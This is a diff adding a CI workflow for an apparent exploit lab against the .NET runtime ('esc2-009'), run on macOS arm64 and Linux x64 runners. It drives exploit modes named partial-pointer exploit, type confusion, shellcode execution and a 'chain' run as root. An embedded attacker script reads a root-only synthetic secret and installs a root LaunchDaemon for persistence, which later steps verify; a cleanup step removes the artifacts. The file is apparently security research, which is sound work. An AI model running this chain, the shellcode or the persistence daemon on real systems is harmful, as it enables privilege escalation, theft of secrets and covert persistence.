@@ -1,0 +1,241 @@
+name: esc2-009 R2 Base64Url arm64 root and x64 AVX2 lab
+run-name: esc2-009 R2 inert Base64Url root/AVX2/shellcode lab
+on: push
+permissions:
+  contents: read
+
+env:
+  DOTNET_CLI_TELEMETRY_OPTOUT: "1"
+  DOTNET_NOLOGO: "1"
+
+jobs:
+  arm64:
+    runs-on: macos-latest
+    timeout-minutes: 50
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v4
+      - name: Host, arch and sudo probe
+        run: |
+          set -x
+          uname -a
+          sw_vers
+          arch
+          id
+          sudo -n true && echo SUDO_NOPASSWD_OK || echo SUDO_NOPASSWD_NO
+      - name: Install pinned SDKs 11.0.101 and 10.0.405
+        run: |
+          set -euxo pipefail
+          curl -sSL https://dot.net/v1/dotnet-install.sh -o /tmp/dotnet-install-esc2009.sh
+          bash /tmp/dotnet-install-esc2009.sh --version 11.0.101 --install-dir "$HOME/.dotnet-1101"
+          bash /tmp/dotnet-install-esc2009.sh --version 10.0.405 --install-dir "$HOME/.dotnet-1005"
+          "$HOME/.dotnet-1101/dotnet" --list-runtimes
+          "$HOME/.dotnet-1005/dotnet" --list-runtimes
+      - name: Build lab and native shellcode allocator
+        run: |
+          set -euxo pipefail
+          "$HOME/.dotnet-1101/dotnet" build labs/esc2-009/lab.csproj -c Release
+          clang -O2 -shared -fPIC -o labs/esc2-009/libshellalloc.dylib labs/esc2-009/shellalloc.c
+          cp labs/esc2-009/libshellalloc.dylib labs/esc2-009/bin/Release/net11.0/
+          cp labs/esc2-009/libshellalloc.dylib labs/esc2-009/bin/Release/net10.0/
+          ls -l labs/esc2-009/bin/Release/net11.0/lab.dll labs/esc2-009/bin/Release/net10.0/lab.dll
+      - name: Non-root full R2 arm suite on both pinned runtimes
+        run: |
+          set -uo pipefail
+          mkdir -p /tmp/esc2009/nonroot
+          for tf in net11.0 net10.0; do
+            case "$tf" in
+              net11.0) D="$HOME/.dotnet-1101/dotnet" ;;
+              net10.0) D="$HOME/.dotnet-1005/dotnet" ;;
+            esac
+            BIN="$GITHUB_WORKSPACE/labs/esc2-009/bin/Release/$tf/lab.dll"
+            L="/tmp/esc2009/nonroot/$tf.log"
+            "$D" "$BIN" sweep > "$L" 2>&1 || true
+            "$D" "$BIN" zeroarm >> "$L" 2>&1 || true
+            for i in $(seq 1 20); do "$D" "$BIN" partial probe; done > "$L.probes" 2>&1 || true
+            grep PPROBE "$L.probes" >> "$L"
+            PB=$(grep -o 'privLow=0x[0-9A-F]*' "$L.probes" | head -1 | sed 's/privLow=0x//')
+            PBU=$(grep -o 'privLow=0x[0-9A-F]*' "$L.probes" | sort -u | wc -l | tr -d ' ')
+            BASES=$(grep -o 'safe=0x[0-9A-F]*' "$L.probes" | sort -u | wc -l | tr -d ' ')
+            echo "PROBE|runs=20|distinct_base_highs=$BASES|distinct_privLows=$PBU|privLow_0x$PB" >> "$L"
+            echo "PARTIAL_BYTE_$tf=$PB" >> "$L"
+            if [ -n "$PB" ]; then "$D" "$BIN" partial exploit "$PB" >> "$L" 2>&1 || true; fi
+            "$D" "$BIN" confuse fakedelegate >> "$L" 2>&1 || true
+            "$D" "$BIN" confuse fakestring >> "$L" 2>&1 || true
+            "$D" "$BIN" shellcode tmp >> "$L" 2>&1 || true
+            "$D" "$BIN" window64 >> "$L" 2>&1 || true
+            ESC2_CMD="echo NONROOT_CB; id -u; whoami" ESC2_CMD2="echo NONROOT_CB2; id -u" "$D" "$BIN" chain >> "$L" 2>&1 || true
+            echo "===== $tf ====="
+            grep -E 'ENV\||SHAPE|SWEEP\||CTRL\||ZEROARM|PPROBE|PROBE\||PARTIAL_BYTE|PARTIAL\||CONFUSE\||SHELLCODE\||WINDOW64\||CHAIN\|' "$L" | sed 's/values=\[[^]]*\]/values=[...]/'
+            echo "SAMPLE_NONROOT_EXEC:"
+            grep EXEC_OUT "$L" | head -2 || true
+          done
+      - name: Prepare synthetic root-only secret and attacker action script
+        run: |
+          set -euxo pipefail
+          sudo mkdir -p /private/var/root/esc2009
+          sudo chmod 700 /private/var/root/esc2009
+          printf 'ROOT-ONLY-SYNTHETIC-SECRET-ESC2-009\n' | sudo tee /private/var/root/esc2009/root-secret.txt >/dev/null
+          sudo chmod 600 /private/var/root/esc2009/root-secret.txt
+          mkdir -p /tmp/esc2009
+          cat > /tmp/esc2009/root-actions.sh <<'EOS'
+          #!/bin/sh
+          mkdir -p /private/var/root/esc2009
+          echo "ROOT_ACTION uid=$(id -u) user=$(whoami)" >> /private/var/root/esc2009/root-proof.txt
+          cat /private/var/root/esc2009/root-secret.txt >> /private/var/root/esc2009/root-proof.txt
+          if [ ! -f /Library/LaunchDaemons/dev.esc2009.persist.plist ]; then
+            cat > /private/var/root/esc2009/persist.sh <<'EOP'
+          #!/bin/sh
+          id -u > /private/var/root/esc2009/persist-uid.txt
+          date -u > /private/var/root/esc2009/persist-proof.txt
+          cat /private/var/root/esc2009/root-secret.txt >> /private/var/root/esc2009/persist-proof.txt
+          EOP
+            chmod 700 /private/var/root/esc2009/persist.sh
+            cat > /Library/LaunchDaemons/dev.esc2009.persist.plist <<'EOP'
+          <?xml version="1.0" encoding="UTF-8"?>
+          <!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+          <plist version="1.0">
+          <dict>
+            <key>Label</key><string>dev.esc2009.persist</string>
+            <key>ProgramArguments</key><array><string>/bin/sh</string><string>/private/var/root/esc2009/persist.sh</string></array>
+            <key>RunAtLoad</key><true/>
+            <key>StartInterval</key><integer>60</integer>
+          </dict>
+          </plist>
+          EOP
+            chmod 644 /Library/LaunchDaemons/dev.esc2009.persist.plist
+            launchctl bootstrap system /Library/LaunchDaemons/dev.esc2009.persist.plist 2>/dev/null || true
+          fi
+          EOS
+          chmod 755 /tmp/esc2009/root-actions.sh
+          echo "NONROOT_READ_ATTEMPT:"
+          cat /private/var/root/esc2009/root-secret.txt 2>&1 || true
+      - name: Root chain as uid 0 on net11.0 (delegate-ref swap and method-pointer patch)
+        run: |
+          set -uo pipefail
+          D="$HOME/.dotnet-1101/dotnet"
+          BIN="$GITHUB_WORKSPACE/labs/esc2-009/bin/Release/net11.0/lab.dll"
+          sudo -n env ESC2_CMD="/bin/sh /tmp/esc2009/root-actions.sh" ESC2_CMD2="id -u; whoami; cat /private/var/root/esc2009/root-secret.txt" ESC2_TRIALS=20 "$D" "$BIN" chain > /tmp/esc2009/root-chain-net11.log 2>&1
+          echo "ROOTCHAIN_NET11_EXIT=$?"
+          grep -E 'ENV\||CHAIN\||EXEC_OUT\||PRIV_CALLBACK' /tmp/esc2009/root-chain-net11.log | tail -25
+          echo "ROOT_PROOF_FILE:"
+          sudo cat /private/var/root/esc2009/root-proof.txt 2>&1 | head -6
+          sudo stat -f '%Su:%Sg %Sp %N' /private/var/root/esc2009/root-proof.txt 2>&1 || true
+      - name: Root chain as uid 0 on net10.0
+        run: |
+          set -uo pipefail
+          D="$HOME/.dotnet-1005/dotnet"
+          BIN="$GITHUB_WORKSPACE/labs/esc2-009/bin/Release/net10.0/lab.dll"
+          sudo -n env ESC2_CMD="/bin/sh /tmp/esc2009/root-actions.sh" ESC2_CMD2="id -u; whoami; cat /private/var/root/esc2009/root-secret.txt" ESC2_TRIALS=20 "$D" "$BIN" chain > /tmp/esc2009/root-chain-net10.log 2>&1
+          echo "ROOTCHAIN_NET10_EXIT=$?"
+          grep -E 'ENV\||CHAIN\||EXEC_OUT\||PRIV_CALLBACK' /tmp/esc2009/root-chain-net10.log | tail -25
+      - name: Root attacker-authored arm64 shellcode via corrupted delegate method pointer
+        run: |
+          set -uo pipefail
+          D="$HOME/.dotnet-1101/dotnet"
+          BIN="$GITHUB_WORKSPACE/labs/esc2-009/bin/Release/net11.0/lab.dll"
+          sudo -n env ESC2_TRIALS=20 "$D" "$BIN" shellcode root > /tmp/esc2009/root-shellcode-net11.log 2>&1
+          echo "ROOTSHELLCODE_EXIT=$?"
+          grep -E 'ENV\||SHELLCODE\||PRIV_CALLBACK\||EXEC_OUT' /tmp/esc2009/root-shellcode-net11.log | tail -10
+          echo "ROOT_SHELLCODE_FILE:"
+          sudo cat /private/var/root/esc2009-shellcode-proof 2>&1 || true
+          sudo stat -f '%Su:%Sg %Sp %N' /private/var/root/esc2009-shellcode-proof 2>&1 || true
+      - name: Root leakless partial-pointer arms on both runtimes
+        run: |
+          set -uo pipefail
+          for tf in net11.0 net10.0; do
+            case "$tf" in
+              net11.0) D="$HOME/.dotnet-1101/dotnet" ;;
+              net10.0) D="$HOME/.dotnet-1005/dotnet" ;;
+            esac
+            BIN="$GITHUB_WORKSPACE/labs/esc2-009/bin/Release/$tf/lab.dll"
+            for i in $(seq 1 5); do sudo -n "$D" "$BIN" partial probe; done > "/tmp/esc2009/root-probe-$tf.log" 2>&1 || true
+            RPB=$(grep -o 'privLow=0x[0-9A-F]*' "/tmp/esc2009/root-probe-$tf.log" | head -1 | sed 's/privLow=0x//')
+            echo "ROOT_PARTIAL_$tf|privLow_0x$RPB"
+            grep PPROBE "/tmp/esc2009/root-probe-$tf.log" || true
+            if [ -n "$RPB" ]; then sudo -n env ESC2_TRIALS=20 "$D" "$BIN" partial exploit "$RPB" > "/tmp/esc2009/root-partial-$tf.log" 2>&1 || true; fi
+            grep -E 'PARTIAL\||PRIV_NATIVE_CALLED|EXEC_OUT|ENV\|' "/tmp/esc2009/root-partial-$tf.log" | tail -8 || true
+          done
+      - name: Persistence after the vulnerable process exits (installed root LaunchDaemon)
+        run: |
+          set -uo pipefail
+          echo "DAEMON_ARTIFACTS:"
+          sudo ls -l /Library/LaunchDaemons/dev.esc2009.persist.plist /private/var/root/esc2009/persist.sh 2>&1 || true
+          echo "AUTORUN_WAIT:"
+          for i in $(seq 1 30); do [ -f /private/var/root/esc2009/persist-proof.txt ] && break; sleep 1; done
+          echo "AUTORUN_PERSIST_PROOF:"
+          sudo cat /private/var/root/esc2009/persist-proof.txt 2>&1 || true
+          echo "AUTORUN_PERSIST_UID:"
+          sudo cat /private/var/root/esc2009/persist-uid.txt 2>&1 || true
+          sudo stat -f '%Su:%Sg %Sp %N' /private/var/root/esc2009/persist-proof.txt 2>&1 || true
+          echo "RELOAD_PERSISTED_DAEMON_AFTER_EXPLOIT_PROCESS_EXIT:"
+          sudo rm -f /private/var/root/esc2009/persist-proof.txt /private/var/root/esc2009/persist-uid.txt
+          sudo launchctl bootout system/dev.esc2009.persist 2>&1 || true
+          sudo launchctl bootstrap system /Library/LaunchDaemons/dev.esc2009.persist.plist 2>&1 || true
+          sleep 3
+          sudo launchctl kickstart -k system/dev.esc2009.persist 2>&1 || true
+          sleep 2
+          sudo cat /private/var/root/esc2009/persist-proof.txt 2>&1 || true
+          sudo cat /private/var/root/esc2009/persist-uid.txt 2>&1 || true
+          sudo stat -f '%Su:%Sg %Sp %N' /private/var/root/esc2009/persist-proof.txt 2>&1 || true
+      - name: Cleanup
+        if: always()
+        run: |
+          set +e
+          sudo launchctl bootout system/dev.esc2009.persist 2>/dev/null
+          sudo rm -f /Library/LaunchDaemons/dev.esc2009.persist.plist
+          sudo rm -rf /private/var/root/esc2009 /private/var/root/esc2009-shellcode-proof
+          rm -rf /tmp/esc2009 /tmp/dotnet-install-esc2009.sh
+          rm -rf "$HOME/.dotnet-1101" "$HOME/.dotnet-1005"
+          echo cleanup-done
+
+  x64avx2:
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v4
+      - name: Host and AVX2 probe
+        run: |
+          set -x
+          uname -a
+          arch
+          id
+          grep -m1 -o 'avx2' /proc/cpuinfo || true
+      - name: Install pinned SDKs 11.0.101 and 10.0.405
+        run: |
+          set -euxo pipefail
+          curl -sSL https://dot.net/v1/dotnet-install.sh -o /tmp/dotnet-install-esc2009.sh
+          bash /tmp/dotnet-install-esc2009.sh --version 11.0.101 --install-dir "$HOME/.dotnet-1101"
+          bash /tmp/dotnet-install-esc2009.sh --version 10.0.405 --install-dir "$HOME/.dotnet-1005"
+          "$HOME/.dotnet-1101/dotnet" --list-runtimes
+          "$HOME/.dotnet-1005/dotnet" --list-runtimes
+      - name: Build lab
+        run: |
+          set -euxo pipefail
+          "$HOME/.dotnet-1101/dotnet" build labs/esc2-009/lab.csproj -c Release
+          ls -l labs/esc2-009/bin/Release/net11.0/lab.dll labs/esc2-009/bin/Release/net10.0/lab.dll
+      - name: x64 AVX2 hardware sweep and zero-byte security arm on both runtimes
+        run: |
+          set -uo pipefail
+          mkdir -p /tmp/esc2009/x64
+          for tf in net11.0 net10.0; do
+            case "$tf" in
+              net11.0) D="$HOME/.dotnet-1101/dotnet" ;;
+              net10.0) D="$HOME/.dotnet-1005/dotnet" ;;
+            esac
+            BIN="$GITHUB_WORKSPACE/labs/esc2-009/bin/Release/$tf/lab.dll"
+            L="/tmp/esc2009/x64/$tf.log"
+            "$D" "$BIN" sweep > "$L" 2>&1 || true
+            "$D" "$BIN" zeroarm >> "$L" 2>&1 || true
+            "$D" "$BIN" partial probe > "$L.probe" 2>&1 || true
+            grep -E 'ENV\||SHAPE|SWEEP\||CTRL\||ZEROARM|PPROBE|PARTIAL\||CONFUSE\||SHELLCODE\||WINDOW64\||CHAIN\|' "$L" | sed 's/values=\[[^]]*\]/values=[...]/'
+            echo "X64_PARTIAL_PROBE_$tf:"; grep PPROBE "$L.probe" || true
+          done
+      - name: Cleanup
+        if: always()
+        run: |
+          set +e
+          rm -rf /tmp/esc2009 /tmp/dotnet-install-esc2009.sh
+          rm -rf "$HOME/.dotnet-1101" "$HOME/.dotnet-1005"
+          echo cleanup-done
